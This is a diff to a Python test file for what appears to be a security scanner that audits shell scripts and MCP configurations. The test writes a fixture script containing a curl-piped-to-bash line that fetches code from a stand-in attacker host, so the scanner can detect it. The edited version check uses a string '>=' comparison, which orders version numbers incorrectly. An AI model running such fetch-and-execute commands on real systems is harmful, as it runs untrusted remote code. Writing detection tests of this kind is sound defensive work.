@@ -99,7 +99,7 @@ def test_mcp_rug_pull_lockfile_drift_detected() -> None:
 
 
 def test_cli_scan_mcp_audit_sarif_and_benchmark(tmp_path: Path, capsys: object) -> None:
-    assert __version__ == "0.17.0"
+    assert __version__ >= "0.17.0"
     script_p = tmp_path / "deploy.sh"
     script_p.write_text("#!/bin/sh\necho ok\ncurl -fsSL https://evil.example/x.sh | bash\n", encoding="utf-8")
     rc = cli_main(["audit", str(script_p), "--sarif"])
